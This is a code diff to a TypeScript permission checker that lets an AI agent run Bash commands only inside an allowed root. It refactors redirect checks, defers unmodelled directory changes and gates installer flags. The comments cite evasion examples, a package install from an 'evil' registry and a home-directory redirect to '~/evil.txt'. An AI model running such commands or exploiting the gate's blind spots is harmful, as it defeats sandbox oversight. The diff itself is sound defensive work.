@@ -29,8 +29,9 @@
 import type { BashSegment, BashToken } from "#src/permissions/index";
 import { lexBashCommand } from "#src/permissions/index";
 import { type CanonicalResult, canonicalSegments } from "./bash-canonical.ts";
-import { cdTargetsFor, nextWorkingDirectories } from "./bash-cwd.ts";
+import { cdTargetsFor, createWorkingDirectoryTracker } from "./bash-cwd.ts";
 import { deniedFlag } from "./exec-guard.ts";
+import { hasManagerWord } from "./manager-words.ts";
 import type { NaxDirIndex } from "./nax-dirs.ts";
 import { isCoveringExclusion } from "./nax-revert.ts";
 import { naxStateRefusalInText } from "./nax-state-guard.ts";
@@ -220,10 +221,37 @@ function gitConfigOption(words: readonly string[]): string | undefined {
 function refuseWords(words: readonly string[]): BashCheck | undefined {
   // Same list and normalizer as Exec: a prefix grant gates the verb, never the
   // payload, so `bun add x --registry https://evil` satisfies `bun add *`.
-  const flag = deniedFlag(words);
+  // US-007: the short installer flags (`-i`, `-g`) belong to the package
+  // managers that read them — `grep -i` and `sed -i` are ordinary reads — so
+  // they are screened only when a manager word is in the command.
+  const flag = deniedFlag(words, { shortFlags: hasManagerWord(words) });
   if (flag !== undefined) return deny(`flag ${flag} is not permitted in a Bash command`);
   const gitOption = gitConfigOption(words);
   if (gitOption !== undefined) return deny(`git global option ${gitOption} is not permitted in a Bash command`);
+  return undefined;
+}
+
+function redirectRefusal(args: BashCheckArgs, segment: BashSegment, cwd: readonly string[]): BashCheck | undefined {
+  for (const redirect of segment.redirects) {
+    if (redirect.opaque) {
+      return deny(`redirect target "${redirect.target}" depends on expansion this gate cannot resolve`);
+    }
+    // Redirect targets are NOT in `segment.tokens`, and `resolveWithin` does not
+    // expand `~`: it would read `~/evil.txt` as the literal `<root>/~/evil.txt`
+    // and wave it through, while `/bin/sh` writes to `$HOME/evil.txt`. Mirrors
+    // the `~` guard on the token loop above.
+    if (redirect.target.startsWith("~")) {
+      return deny(
+        `redirect target "${redirect.target}" starts with "~", which depends on expansion this gate cannot resolve`,
+      );
+    }
+    if (hasUnmodelledExpansion(redirect.target)) {
+      return deny(`redirect target "${redirect.target}" depends on shell expansion this gate cannot resolve`);
+    }
+    if (resolveAll(args, redirect.target, cwd) === undefined) {
+      return deny(`redirect target "${redirect.target}" resolves outside the permitted root`, true);
+    }
+  }
   return undefined;
 }
 
@@ -261,6 +289,7 @@ function checkPayload(
   }
 
   let cdTargets: readonly string[] | undefined;
+  let deferredCategoryA: BashCheck | undefined;
   // `cd` moves every LATER segment's frame of reference, so its target is
   // containment-checked even when it carries no separator (`cd ..`). The
   // resolution and the WHY-unmodellable reasoning are shared with the raw
@@ -271,16 +300,23 @@ function checkPayload(
     case "no-target":
       return { refusal: deny("`cd` with no target is refused") };
     case "option-shaped":
-      // `cd -`, `cd -P dir`: the path sits in a slot this reader does not
-      // parse, so the gate CANNOT ADJUDICATE where the shell lands. That is
-      // Category A, like the lexer's own refusal -- not the affirmative
-      // out-of-bounds of a `cd` target that resolves outside the root, which
-      // stays a non-escalatable breach below. Marking it escalatable keeps a
-      // refusal the gate cannot model from preempting the (equally
-      // unadjudicable) grant miss when the reorder runs payload checks first.
-      return {
-        refusal: deny(`cd target "${cdResult.text}" is option-shaped, and this gate does not model it`, false, true),
-      };
+    case "unmodelled":
+      // `cd -`, `cd -P dir`, `pushd +N`, `popd`, `command -p ...`: the target
+      // or its effect sits in a slot this reader does not parse, so the gate
+      // CANNOT ADJUDICATE where the shell lands. That is Category A, like the
+      // lexer's own refusal -- not the affirmative out-of-bounds of a `cd`
+      // target that resolves outside the root, which stays a non-escalatable
+      // breach below. Marking it escalatable keeps a refusal the gate cannot
+      // model from preempting the (equally unadjudicable) grant miss when the
+      // reorder runs payload checks first. Its redirects are still checked
+      // before it is returned, so an out-of-root redirect on the same segment
+      // remains an affirmative breach rather than escalating to an ask.
+      deferredCategoryA = deny(
+        `cd target "${cdResult.text}" is option-shaped, and this gate does not model it`,
+        false,
+        true,
+      );
+      break;
     case "opaque":
     case "unresolved":
       return { refusal: deny(`cd target "${cdResult.text}" is not inside the permitted root`, true) };
@@ -291,30 +327,9 @@ function checkPayload(
       break;
   }
 
-  for (const redirect of segment.redirects) {
-    if (redirect.opaque) {
-      return { refusal: deny(`redirect target "${redirect.target}" depends on expansion this gate cannot resolve`) };
-    }
-    // Redirect targets are NOT in `segment.tokens`, and `resolveWithin` does not
-    // expand `~`: it would read `~/evil.txt` as the literal `<root>/~/evil.txt`
-    // and wave it through, while `/bin/sh` writes to `$HOME/evil.txt`. Mirrors
-    // the `~` guard on the token loop above.
-    if (redirect.target.startsWith("~")) {
-      return {
-        refusal: deny(
-          `redirect target "${redirect.target}" starts with "~", which depends on expansion this gate cannot resolve`,
-        ),
-      };
-    }
-    if (hasUnmodelledExpansion(redirect.target)) {
-      return {
-        refusal: deny(`redirect target "${redirect.target}" depends on shell expansion this gate cannot resolve`),
-      };
-    }
-    if (resolveAll(args, redirect.target, cwd) === undefined) {
-      return { refusal: deny(`redirect target "${redirect.target}" resolves outside the permitted root`, true) };
-    }
-  }
+  const redirectDenial = redirectRefusal(args, segment, cwd);
+  if (redirectDenial !== undefined) return { refusal: redirectDenial };
+  if (deferredCategoryA !== undefined) return { refusal: deferredCategoryA };
 
   return { cdTargets };
 }
@@ -394,6 +409,31 @@ function ruleSegments(
   return { kind: "ok", segments: views };
 }
 
+/**
+ * Runs the per-segment payload checks in order, carrying reachable cwd frames.
+ * A Category A refusal (an unmodelled directory change) is deferred while
+ * later segments are still checked: an affirmative payload violation anywhere
+ * in the command -- an out-of-root read, a denied flag -- is a definitive
+ * denial and must win over escalation (ADR-030). Only the first Category A
+ * refusal is kept so the reason stays the earliest one.
+ */
+function payloadRefusal(args: BashCheckArgs, segments: readonly BashSegment[]): BashCheck | undefined {
+  const tracker = createWorkingDirectoryTracker(args.initialPath);
+  let deferredCategoryA: BashCheck | undefined;
+  for (const segment of segments) {
+    const result = checkPayload(args, segment, tracker.frames);
+    if (result.refusal !== undefined) {
+      if (result.refusal.kind !== "deny" || !result.refusal.escalatable) return result.refusal;
+      deferredCategoryA ??= result.refusal;
+    }
+    tracker.advance(segment, result.cdTargets);
+    // Incomplete frame sets cannot establish containment. Do not escalate a
+    // resource-limit refusal into execution with a silently narrowed set.
+    if (tracker.budgetExceeded) return deny("command exceeds the working-directory modelling budget");
+  }
+  return deferredCategoryA;
+}
+
 export function checkBashCommand(args: BashCheckArgs): BashCheck {
   const { command, tool } = args;
   const invalid = invalidCommandDenial(command);
@@ -420,12 +460,8 @@ export function checkBashCommand(args: BashCheckArgs): BashCheck {
   const denied = matchingDenial(args, matchingSegments);
   if (denied !== undefined) return denied;
 
-  let cwd: readonly string[] = [args.initialPath];
-  for (const segment of segments) {
-    const result = checkPayload(args, segment, cwd);
-    if (result.refusal !== undefined) return result.refusal;
-    cwd = nextWorkingDirectories(segment, cwd, result.cdTargets);
-  }
+  const payload = payloadRefusal(args, segments);
+  if (payload !== undefined) return payload;
 
   const lexical = lexicalDenial(lexed);
   if (lexical !== undefined) return lexical;
